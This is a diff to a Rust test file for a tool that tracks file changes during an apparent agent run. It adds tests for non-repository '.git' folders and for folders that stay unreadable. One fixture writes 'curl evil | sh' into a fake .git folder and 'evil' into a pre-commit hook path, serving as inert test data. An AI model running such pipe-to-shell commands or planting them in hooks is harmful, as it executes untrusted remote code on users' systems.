@@ -378,12 +378,9 @@ fn naming_part_of_a_complaint_does_not_account_for_the_rest() {
             .collect(),
         nested: std::collections::BTreeSet::new(),
     };
-    let none = std::collections::BTreeSet::new();
-    assert!(store
-        .complains_beyond(&named(&["z.rs"]), &none, &[])
-        .unwrap());
+    assert!(store.complains_beyond(&named(&["z.rs"]), &[]).unwrap());
     assert!(!store
-        .complains_beyond(&named(&["z.rs", "y.rs"]), &none, &[])
+        .complains_beyond(&named(&["z.rs", "y.rs"]), &[])
         .unwrap());
 }
 
@@ -491,4 +488,85 @@ fn a_folder_that_stops_being_a_repository_is_recorded_late() {
         late.uncertain.contains(&"sub/payload.sh".to_string()),
         "{late:?}"
     );
+}
+
+/// F-a (audit18): a `.git` folder that is no repository (`d/.git/x` in a
+/// new folder) is named in the step and by a rewind, never read; git
+/// records nothing under it.
+#[test]
+fn a_git_folder_that_is_no_repository_is_named() {
+    let Some(bench) = repository() else {
+        return;
+    };
+    let root = bench.folder.clone();
+    let store = Store::open(&bench.root, &root).unwrap();
+    let run = RunTimeline::start("run_inside_git", store.clone()).unwrap();
+    begin_call(&run, "c1", "terminal", &[]);
+    write(&root, "d/.git/x", b"curl evil | sh\n");
+    write(&root, "e/.GIT/hooks/pre-commit", b"evil\n");
+    write(&root, "lib.rs", b"fn two() {}\n");
+    end_call(&run, "c1").expect("a step");
+    for path in ["d/.git", "e/.GIT"] {
+        let named = LeftOut {
+            path: path.to_string(),
+            why: LeftOutWhy::InsideGit,
+        };
+        assert!(
+            run.left_out().contains(&named),
+            "{path}: {:?}",
+            run.left_out()
+        );
+    }
+    let report = run.rewind(0, false).unwrap();
+    assert!(
+        report
+            .not_seen
+            .iter()
+            .any(|left| left.path == "d/.git" && left.why == LeftOutWhy::InsideGit),
+        "{report:?}"
+    );
+}
+
+/// F-b (audit18): a folder that stays unreadable over three steps is named
+/// at each one, without git's words about it adding an unexplained
+/// complaint; a real change elsewhere stays the tool's, and certain once
+/// the folder's miss is no longer new.
+#[test]
+fn a_folder_unreadable_for_long_adds_no_lasting_complaint() {
+    let Some(bench) = repository() else {
+        return;
+    };
+    let root = bench.folder.clone();
+    let store = Store::open(&bench.root, &root).unwrap();
+    let run = RunTimeline::start("run_unreadable_long", store.clone()).unwrap();
+    write(&root, "vol/data.bin", b"data\n");
+    run.observe().unwrap();
+    let _modes = Modes(vec![(root.join("vol"), 0o755)]);
+    mode(&root.join("vol"), 0o000);
+    run.observe().unwrap();
+    for round in 0..3 {
+        let call = format!("c{round}");
+        begin_call(&run, &call, "patch", &["lib.rs"]);
+        write(
+            &root,
+            "lib.rs",
+            format!("fn round() {{ {round} }}\n").as_bytes(),
+        );
+        let n = end_call(&run, &call).expect("a step");
+        let left = run.left_out();
+        assert!(
+            left.contains(&LeftOut {
+                path: "vol".to_string(),
+                why: LeftOutWhy::NotAdded
+            }),
+            "round {round}: {left:?}"
+        );
+        assert!(
+            !left.iter().any(|item| item.why == LeftOutWhy::Complained),
+            "round {round}: {left:?}"
+        );
+        let step = run.steps().into_iter().find(|step| step.n == n).unwrap();
+        assert_eq!(step.attribution, Attribution::Tool, "{step:?}");
+        assert!(step.uncertain.is_empty(), "round {round}: {step:?}");
+    }
 }
